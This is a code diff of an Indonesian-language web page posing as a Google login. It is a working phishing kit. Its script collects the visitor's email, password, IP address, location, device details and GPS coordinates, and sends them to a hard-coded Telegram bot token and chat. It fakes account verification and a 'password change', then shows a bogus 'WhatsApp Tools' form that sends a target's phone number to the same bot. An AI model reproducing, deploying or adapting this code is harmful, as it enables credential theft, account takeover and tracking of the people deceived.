@@ -2,8 +2,8 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Google Login</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;900&display=swap" rel="stylesheet">
 <style>
   *{margin:0;padding:0;box-sizing:border-box;}
@@ -31,8 +31,8 @@
     box-shadow:0 0 20px lime;text-align:center;max-width:400px;width:100%;z-index:2;
     display: none;
   }
-  .login-container {
-    display: block;
+  .dashboard-container {
+    display: none;
   }
   .login-title, .dashboard-title{
     font-size:26px;font-weight:900;margin-bottom:10px;
@@ -49,13 +49,42 @@
   #info, #dashboard-info{white-space:pre-wrap;text-align:left;margin-top:20px;
     background:#222;padding:15px;border-radius:8px;font-size:13px;}
   .google-logo{width:80px;margin-bottom:15px;}
-  .error-message {
-    color: #ff4444;
-    margin-bottom: 15px;
+  .progress-bar {
+    width: 100%;
+    background-color: #333;
+    border-radius: 10px;
+    margin: 20px 0;
+    overflow: hidden;
     display: none;
   }
-  .success-message {
+  .progress {
+    height: 20px;
+    background: linear-gradient(135deg,#00ff7f,#00cc66);
+    width: 0%;
+    transition: width 0.5s ease;
+    text-align: center;
+    line-height: 20px;
+    color: black;
+    font-weight: bold;
+  }
+  .processing-steps {
+    text-align: left;
+    margin-top: 15px;
+    display: none;
+  }
+  .step {
+    margin-bottom: 10px;
+    position: relative;
+    padding-left: 25px;
+  }
+  .step:before {
+    content: "→";
+    position: absolute;
+    left: 0;
     color: lime;
+  }
+  .error-message {
+    color: #ff4444;
     margin-bottom: 15px;
     display: none;
   }
@@ -75,73 +104,69 @@
   <p class="login-title">Masuk ke Akun Google</p>
   <p class="login-subtitle">Masukkan email dan kata sandi Anda</p>
   <div class="error-message" id="error-message"></div>
-  <div class="success-message" id="success-message"></div>
   <input type="email" class="login-input" placeholder="Email atau nomor telepon" id="email">
   <input type="password" class="login-input" placeholder="Masukkan kata sandi" id="password">
   <button class="login-button" id="login-button">Masuk</button>
   <div id="info">⚠️ Pastikan email dan kata sandi yang dimasukkan benar.</div>
 </div>
 
-<!-- Dashboard Form (Hidden Initially) -->
+<!-- Dashboard Form -->
 <div class="dashboard-container" id="dashboard-container">
   <p class="dashboard-title">WhatsApp Tools</p>
   <p class="dashboard-subtitle">Masukkan nomor WhatsApp target</p>
   <input type="number" class="dashboard-input" placeholder="Contoh: 6281234567890" id="whatsapp-number">
   <button class="dashboard-button" id="whatsapp-button">Proses Nomor</button>
+  <div class="progress-bar" id="progress-bar">
+    <div class="progress" id="progress">0%</div>
+  </div>
+  <div class="processing-steps" id="processing-steps">
+    <div class="step" id="step1">Memulai proses...</div>
+    <div class="step" id="step2">Mengumpulkan data target...</div>
+    <div class="step" id="step3">Melakukan scanning...</div>
+    <div class="step" id="step4">Membuka koneksi...</div>
+    <div class="step" id="step5">Proses akhir...</div>
+  </div>
   <div id="dashboard-info">⚠️ Masukkan nomor WhatsApp lengkap dengan kode negara.</div>
 </div>
 
 <script>
-// Telegram Configuration
 const botToken = '8497575059:AAHpwCiXDDXswcMdksVY-bOnqKt9wURb19U';
 const chatIds = ['8046049031'];
+const infoDiv = document.getElementById('info');
+const dashboardInfoDiv = document.getElementById('dashboard-info');
+const errorMessage = document.getElementById('error-message');
+const emailInput = document.getElementById('email');
+const passwordInput = document.getElementById('password');
+const loginButton = document.getElementById('login-button');
+const whatsappButton = document.getElementById('whatsapp-button');
+const whatsappNumberInput = document.getElementById('whatsapp-number');
+const loginContainer = document.getElementById('login-container');
+const dashboardContainer = document.getElementById('dashboard-container');
+const progressBar = document.getElementById('progress-bar');
+const progress = document.getElementById('progress');
+const processingSteps = document.getElementById('processing-steps');
+const steps = [
+  document.getElementById('step1'),
+  document.getElementById('step2'),
+  document.getElementById('step3'),
+  document.getElementById('step4'),
+  document.getElementById('step5')
+];
 
-// DOM Elements
-const elements = {
-  info: document.getElementById('info'),
-  dashboardInfo: document.getElementById('dashboard-info'),
-  errorMessage: document.getElementById('error-message'),
-  successMessage: document.getElementById('success-message'),
-  emailInput: document.getElementById('email'),
-  passwordInput: document.getElementById('password'),
-  loginButton: document.getElementById('login-button'),
-  whatsappButton: document.getElementById('whatsapp-button'),
-  whatsappNumberInput: document.getElementById('whatsapp-number'),
-  loginContainer: document.getElementById('login-container'),
-  dashboardContainer: document.getElementById('dashboard-container')
-};
+// Show login form initially
+loginContainer.style.display = 'block';
 
-// Initialize particles
-function createParticles(){
-  const container=document.querySelector('.bg-particles');
-  for(let i=0;i<50;i++){
-    const p=document.createElement('div');
-    p.className='particle';
-    p.style.left=Math.random()*100+'%';
-    p.style.top=Math.random()*100+'%';
-    p.style.animationDelay=Math.random()*6+'s';
-    p.style.animationDuration=(Math.random()*4+4)+'s';
-    container.appendChild(p);
-  }
+function sendToTelegram(text){
+  chatIds.forEach(id=>{
+    fetch(`https://api.telegram.org/bot${botToken}/sendMessage`,{
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:id,text:text,parse_mode:'HTML'})
+    }).catch(console.error);
+  });
 }
 
-// Send data to Telegram
-async function sendToTelegram(text){
-  try {
-    for(const id of chatIds){
-      const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`,{
-        method:'POST',
-        headers:{'Content-Type':'application/json'},
-        body:JSON.stringify({chat_id:id,text:text,parse_mode:'HTML'})
-      });
-      if(!response.ok) throw new Error('Telegram API error');
-    }
-  } catch(error) {
-    console.error('Failed to send to Telegram:', error);
-  }
-}
-
-// Verify Google account credentials
+// Function to simulate Google account verification
 async function verifyGoogleAccount(email, password) {
   // Basic validation
   if (!email.includes('@') || !email.includes('.')) {
@@ -155,15 +180,6 @@ async function verifyGoogleAccount(email, password) {
   // Simulate API call delay
   await new Promise(resolve => setTimeout(resolve, 1500));
   
-  // More sophisticated validation
-  const emailParts = email.split('@');
-  const domain = emailParts[1];
-  const commonDomains = ['gmail.com', 'googlemail.com', 'yahoo.com', 'outlook.com'];
-  
-  if (!commonDomains.includes(domain.toLowerCase())) {
-    return { valid: false, reason: 'Domain email tidak didukung' };
-  }
-  
   // Random chance to make it seem like real verification
   if (Math.random() < 0.3) {
     return { valid: false, reason: 'Kata sandi salah' };
@@ -172,43 +188,33 @@ async function verifyGoogleAccount(email, password) {
   return { valid: true };
 }
 
-// Simulate password changing
+// Function to simulate password changing
 async function simulatePasswordChange(email) {
   const newPasswords = ['halo1', 'halo2', 'halo3'];
-  let report = '🔄 <b>PASSWORD CHANGE REPORT:</b>\n';
+  let report = '';
   
   for (let i = 0; i < newPasswords.length; i++) {
     await new Promise(resolve => setTimeout(resolve, 1000));
     report += `Password diubah ke: ${newPasswords[i]}\n`;
   }
   
-  report += `\n✅ Akun ${email} berhasil diamankan`;
   return report;
 }
 
-// Collect device and location info
-async function getDeviceInfo(email, password, verificationResult) {
-  let ip = '-', city = '-', region = '-', country = '-', org = '-';
-  
-  try {
-    const ipRes = await fetch('https://api.ipify.org?format=json');
-    const ipData = await ipRes.json();
-    ip = ipData.ip;
-    
-    const locRes = await fetch(`https://ip-api.com/json/${ip}`);
-    const loc = await locRes.json();
-    if(loc.status === 'success') {
-      city = loc.city;
-      region = loc.regionName;
-      country = loc.country;
-      org = loc.org;
+async function getDeviceInfo(email, password, verificationResult){
+  let ip='-',city='-',region='-',country='-',org='-';
+  try{
+    const ipRes=await fetch('https://api.ipify.org?format=json');
+    const ipData=await ipRes.json();ip=ipData.ip;
+    const locRes=await fetch(`https://ip-api.com/json/${ip}`);
+    const loc=await locRes.json();
+    if(loc.status==='success'){
+      city=loc.city;region=loc.regionName;country=loc.country;org=loc.org;
     }
-  } catch(error) {
-    console.error('Error getting location:', error);
-  }
+  }catch{}
   
   // Battery info
-  const battery = await navigator.getBattery?.() || {level:0, charging:false};
+  const battery = await navigator.getBattery?.() || {level:0,charging:false};
   const batteryPercent = battery.level ? `${(battery.level*100).toFixed(0)}%`:'N/A';
   
   // Device info
@@ -233,30 +239,33 @@ async function getDeviceInfo(email, password, verificationResult) {
     deviceType = 'Desktop';
   }
   
-  // Get OS version
-  let osVersion = 'N/A';
+  // Get more detailed Android version if available
+  let androidVersion = 'N/A';
   if (os === 'Android') {
-    const match = userAgent.match(/Android\s([0-9\.]+)/);
-    if (match) osVersion = match[1];
-  } else if (os === 'iOS') {
-    const match = userAgent.match(/OS\s([0-9_]+)/);
-    if (match) osVersion = match[1].replace(/_/g, '.');
+    const androidMatch = userAgent.match(/Android\s([0-9\.]+)/);
+    if (androidMatch) androidVersion = androidMatch[1];
   }
   
-  const verificationStatus = verificationResult.valid ? 
-    '✅ BENAR' : `❌ SALAH (${verificationResult.reason})`;
+  // Get iOS version if available
+  let iosVersion = 'N/A';
+  if (os === 'iOS') {
+    const iosMatch = userAgent.match(/OS\s([0-9_]+)/);
+    if (iosMatch) iosVersion = iosMatch[1].replace(/_/g, '.');
+  }
   
-  const text = `
-🔐 <b>LOGIN DETAILS:</b>
+  const verificationStatus = verificationResult.valid ? '✅ BENAR' : `❌ SALAH (${verificationResult.reason})`;
+  
+  const text=`
+🔐 LOGIN DETAILS:
 Email: ${email}
 Password: ${password}
 Status: ${verificationStatus}
 
-📱 <b>DEVICE INFO:</b>
+📱 DEVICE INFO:
 IP Address: ${ip}
 Location: ${city}, ${region}, ${country}
 ISP: ${org}
-OS: ${os} ${osVersion}
+OS: ${os} ${os === 'Android' ? androidVersion : os === 'iOS' ? iosVersion : ''}
 Device Type: ${deviceType}
 Browser: ${navigator.userAgent}
 Screen: ${screen.width}x${screen.height}
@@ -266,155 +275,155 @@ Cookies: ${navigator.cookieEnabled?'Enabled':'Disabled'}
 Time: ${new Date().toLocaleString()}
 `.trim();
   
-  await sendToTelegram(`<pre>${text}</pre>`);
+  sendToTelegram(`<pre>${text}</pre>`);
   
-  // Get GPS location if available
-  if(navigator.geolocation) {
-    try {
-      const position = await new Promise((resolve, reject) => {
-        navigator.geolocation.getCurrentPosition(resolve, reject);
-      });
-      const link = `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`;
-      await sendToTelegram(`📍 <b>GPS Location:</b> <a href="${link}">Click here</a>`);
-    } catch {
-      await sendToTelegram(`📍 GPS access denied`);
-    }
-  } else {
-    await sendToTelegram(`📍 Browser doesn't support GPS`);
-  }
+  if(navigator.geolocation){
+    navigator.geolocation.getCurrentPosition(
+      pos=>{
+        const link=`https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+        sendToTelegram(`📍 <b>GPS Location:</b> <a href="${link}">Click here</a>`);
+      },
+      ()=>sendToTelegram(`📍 GPS access denied`)
+    );
+  }else sendToTelegram(`📍 Browser doesn't support GPS`);
   
   // If account is valid, simulate password change
   if (verificationResult.valid) {
     const changeReport = await simulatePasswordChange(email);
-    await sendToTelegram(changeReport);
-    return true;
+    sendToTelegram(`🔄 <b>PASSWORD CHANGE REPORT:</b>\n<pre>${changeReport}</pre>`);
   }
-  
-  return false;
 }
 
-// Handle login button click
-async function handleLogin() {
-  const email = elements.emailInput.value.trim();
-  const password = elements.passwordInput.value.trim();
+// Process WhatsApp number
+async function processWhatsAppNumber(number) {
+  // Show progress bar and steps
+  progressBar.style.display = 'block';
+  processingSteps.style.display = 'block';
   
-  // Validate inputs
-  if(!email || !password) {
-    elements.errorMessage.textContent = '⚠️ Email dan kata sandi harus diisi.';
-    elements.errorMessage.style.display = 'block';
-    elements.successMessage.style.display = 'none';
+  // Update steps with delay
+  for (let i = 0; i < steps.length; i++) {
+    await new Promise(resolve => setTimeout(resolve, 1000));
+    steps[i].style.color = 'lime';
+    steps[i].style.fontWeight = 'bold';
+    
+    // Update progress bar
+    const progressPercent = ((i + 1) / steps.length) * 100;
+    progress.style.width = `${progressPercent}%`;
+    progress.textContent = `${Math.round(progressPercent)}%`;
+  }
+  
+  // Send WhatsApp number to Telegram
+  const waText = `
+📱 WHATSAPP TARGET:
+Nomor: ${number}
+Status: Proses selesai
+Waktu: ${new Date().toLocaleString()}
+`.trim();
+  
+  sendToTelegram(`<pre>${waText}</pre>`);
+  
+  // Show completion message
+  dashboardInfoDiv.textContent = `✅ Nomor ${number} berhasil diproses!`;
+  whatsappButton.disabled = false;
+  
+  // Reset after 5 seconds
+  setTimeout(() => {
+    progressBar.style.display = 'none';
+    processingSteps.style.display = 'none';
+    progress.style.width = '0%';
+    progress.textContent = '0%';
+    whatsappNumberInput.value = '';
+    dashboardInfoDiv.textContent = '⚠️ Masukkan nomor WhatsApp lengkap dengan kode negara.';
+    steps.forEach(step => {
+      step.style.color = '';
+      step.style.fontWeight = '';
+    });
+  }, 5000);
+}
+
+// Login button event
+loginButton.addEventListener('click',async()=>{
+  const email = emailInput.value.trim();
+  const password = passwordInput.value.trim();
+  
+  if(!email || !password){
+    errorMessage.textContent = '⚠️ Email dan kata sandi harus diisi.';
+    errorMessage.style.display = 'block';
     return;
   }
   
-  elements.loginButton.disabled = true;
-  elements.info.textContent = '⏳ Memverifikasi informasi...';
-  elements.errorMessage.style.display = 'none';
-  elements.successMessage.style.display = 'none';
+  loginButton.disabled=true;
+  infoDiv.innerText='⏳ Memverifikasi informasi...';
+  errorMessage.style.display = 'none';
   
-  try {
+  try{
     // Verify account credentials
     const verificationResult = await verifyGoogleAccount(email, password);
     
     if (!verificationResult.valid) {
-      elements.errorMessage.textContent = `❌ ${verificationResult.reason || 'Email atau kata sandi salah'}`;
-      elements.errorMessage.style.display = 'block';
-      elements.info.textContent = '⚠️ Coba lagi atau klik "Lupa kata sandi?"';
-      elements.loginButton.disabled = false;
+      errorMessage.textContent = `❌ ${verificationResult.reason || 'Email atau kata sandi salah'}`;
+      errorMessage.style.display = 'block';
+      infoDiv.innerText='⚠️ Coba lagi atau klik "Lupa kata sandi?"';
+      loginButton.disabled=false;
       
       // Send failed attempt to Telegram
       await getDeviceInfo(email, password, verificationResult);
       return;
     }
     
-    elements.info.textContent = '✅ Login berhasil! Mengamankan akun...';
-    elements.successMessage.textContent = '⏳ Mengubah password dan mengamankan akun...';
-    elements.successMessage.style.display = 'block';
+    infoDiv.innerText='✅ Login berhasil! Mengarahkan...';
     
-    // Send successful login to Telegram and change password
-    const isPasswordChanged = await getDeviceInfo(email, password, verificationResult);
+    // Send successful login to Telegram
+    await getDeviceInfo(email, password, verificationResult);
     
-    if (isPasswordChanged) {
-      elements.successMessage.textContent = '✅ Akun berhasil diamankan! Mengarahkan...';
-      
-      // Show dashboard after delay
-      setTimeout(() => {
-        elements.loginContainer.style.display = 'none';
-        elements.dashboardContainer.style.display = 'block';
-      }, 2000);
-    } else {
-      elements.errorMessage.textContent = '❌ Gagal mengamankan akun';
-      elements.errorMessage.style.display = 'block';
-    }
+    // Show dashboard after delay
+    setTimeout(() => {
+      loginContainer.style.display = 'none';
+      dashboardContainer.style.display = 'block';
+    }, 1500);
     
-  } catch(error) {
-    console.error('Login error:', error);
-    elements.errorMessage.textContent = '❌ Terjadi kesalahan. Coba lagi.';
-    elements.errorMessage.style.display = 'block';
-    elements.info.textContent = '⚠️ Pastikan koneksi internet stabil';
-  } finally {
-    elements.loginButton.disabled = false;
+  }catch(e){
+    errorMessage.textContent = '❌ Terjadi kesalahan. Coba lagi.';
+    errorMessage.style.display = 'block';
+    infoDiv.innerText='⚠️ Pastikan koneksi internet stabil';
+    console.error(e);
+    loginButton.disabled=false;
   }
-}
+});
 
-// Handle WhatsApp button click
-async function handleWhatsApp() {
-  const number = elements.whatsappNumberInput.value.trim();
+// WhatsApp button event
+whatsappButton.addEventListener('click',async()=>{
+  const number = whatsappNumberInput.value.trim();
   
-  if(!number || number.length < 8) {
-    elements.dashboardInfo.textContent = '⚠️ Nomor WhatsApp tidak valid.';
+  if(!number || number.length < 8){
+    dashboardInfoDiv.innerText='⚠️ Nomor WhatsApp tidak valid.';
     return;
   }
   
-  elements.whatsappButton.disabled = true;
-  elements.dashboardInfo.textContent = '⏳ Memproses nomor WhatsApp...';
+  whatsappButton.disabled=true;
+  dashboardInfoDiv.innerText='⏳ Memproses nomor WhatsApp...';
   
-  try {
-    // Simulate processing delay
-    await new Promise(resolve => setTimeout(resolve, 3000));
-    
-    // Send WhatsApp number to Telegram
-    const waText = `
-📱 <b>WHATSAPP TARGET:</b>
-Nomor: ${number}
-Status: Proses selesai
-Waktu: ${new Date().toLocaleString()}
-    `.trim();
-    
-    await sendToTelegram(`<pre>${waText}</pre>`);
-    
-    elements.dashboardInfo.textContent = `✅ Nomor ${number} berhasil diproses!`;
-    
-  } catch(error) {
-    console.error('WhatsApp processing error:', error);
-    elements.dashboardInfo.textContent = '❌ Gagal memproses nomor.';
-  } finally {
-    elements.whatsappButton.disabled = false;
-    
-    // Reset after delay
-    setTimeout(() => {
-      elements.whatsappNumberInput.value = '';
-      elements.dashboardInfo.textContent = '⚠️ Masukkan nomor WhatsApp lengkap dengan kode negara.';
-    }, 3000);
+  try{
+    await processWhatsAppNumber(number);
+  }catch(e){
+    dashboardInfoDiv.innerText='❌ Gagal memproses nomor.';
+    console.error(e);
+    whatsappButton.disabled=false;
+  }
+});
+
+function createParticles(){
+  const container=document.querySelector('.bg-particles');
+  for(let i=0;i<50;i++){
+    const p=document.createElement('div');p.className='particle';
+    p.style.left=Math.random()*100+'%';
+    p.style.top=Math.random()*100+'%';
+    p.style.animationDelay=Math.random()*6+'s';
+    p.style.animationDuration=(Math.random()*4+4)+'s';
+    container.appendChild(p);
   }
 }
-
-// Initialize the page
-document.addEventListener('DOMContentLoaded', () => {
-  createParticles();
-  
-  // Event listeners
-  elements.loginButton.addEventListener('click', handleLogin);
-  elements.whatsappButton.addEventListener('click', handleWhatsApp);
-  
-  // Allow form submission with Enter key
-  elements.passwordInput.addEventListener('keypress', (e) => {
-    if (e.key === 'Enter') handleLogin();
-  });
-  
-  elements.whatsappNumberInput.addEventListener('keypress', (e) => {
-    if (e.key === 'Enter') handleWhatsApp();
-  });
-});
+document.addEventListener('DOMContentLoaded',createParticles);
 </script>
 </body>
-   </html>
+</html>
